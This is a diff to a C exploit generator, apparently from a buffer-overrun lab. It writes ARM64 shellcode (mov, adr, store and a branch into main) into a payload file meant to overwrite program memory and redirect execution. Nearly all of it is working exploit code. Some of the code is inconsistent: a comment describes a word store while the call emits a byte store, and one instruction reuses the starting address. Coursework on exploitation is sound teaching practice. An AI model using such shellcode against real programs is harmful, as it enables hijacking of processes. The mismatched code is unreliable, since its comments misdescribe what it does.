@@ -19,18 +19,23 @@ int main(void) {
 
     shellcode_addr = 0x420058UL + sizeof(name) + padding;
 
-    /* mov w1, #0x41 ('A') */
+    /* mov w2, #0x00002B41 ('A+\0', little endian) */
     pc_addr = shellcode_addr;
-    uiData = MiniAssembler_mov(1, 0x41);
+    uiData = MiniAssembler_mov(2, 0x2B41);
     fwrite(&uiData, sizeof(unsigned int), 1, psFile);
 
-    /* adr x0, 0x420044 */
+    /* adr x1, 0x420044 */
     pc_addr = shellcode_addr + 1U * sizeof(unsigned int);
-    uiData = MiniAssembler_adr(0, 0x420044UL, pc_addr);
+    uiData = MiniAssembler_adr(1, 0x420044UL, pc_addr);
     fwrite(&uiData, sizeof(unsigned int), 1, psFile);
 
-    /* strb w1, [x0] */
-    uiData = MiniAssembler_strb(1, 0);
+    /* str w2, [x1] */
+    uiData = MiniAssembler_strb(2, 1);
+    fwrite(&uiData, sizeof(unsigned int), 1, psFile);
+
+    /* mov w2, #0x00007325 ('%s\0', little endian) */
+    pc_addr = shellcode_addr;
+    uiData = MiniAssembler_mov(2, 0x7325);
     fwrite(&uiData, sizeof(unsigned int), 1, psFile);
 
     /* b 0x40089c (<main+64>) */
